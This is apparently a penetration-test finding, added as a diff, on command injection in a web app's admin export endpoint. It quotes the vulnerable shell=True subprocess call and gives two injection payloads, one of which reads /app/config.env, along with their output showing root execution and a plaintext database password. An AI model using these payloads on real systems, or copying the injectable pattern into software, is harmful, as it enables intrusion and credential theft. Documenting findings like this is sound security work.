@@ -1,0 +1,24 @@
+# Finding 09 - command injection in admin export tool : BASELINE (625f72f), :8091
+# 2026-12-13T00:36:00Z
+
+Vulnerable code (web/app.py, admin_export_info):
+    subprocess.run('ls -l ' + EXPORT_DIR + name, shell=True, ...)
+Precondition: an admin session. Here it came from the git-history password (finding 10).
+
+## Attack A - run an OS command and see who we are
+POST /admin/export-info   name = '; id'
+total 4
+-rw-r--r-- 1 root root 50 Dec 12 23:53 transactions-2026-11.csv
+uid=0(root) gid=0(root) groups=0(root)
+
+
+## Attack B - chain commands and read a file the tool should never expose
+POST /admin/export-info   name = "; id; echo "--- arbitrary file read: the plaintext DB password file ---"; cat /app/config.env"
+total 4
+-rw-r--r-- 1 root root 50 Dec 12 23:53 transactions-2026-11.csv
+uid=0(root) gid=0(root) groups=0(root)
+--- arbitrary file read: the plaintext DB password file ---
+DB_PASSWORD=canteen_pg_pw_2025
+
+
+=> Arbitrary command execution as root inside the web container.
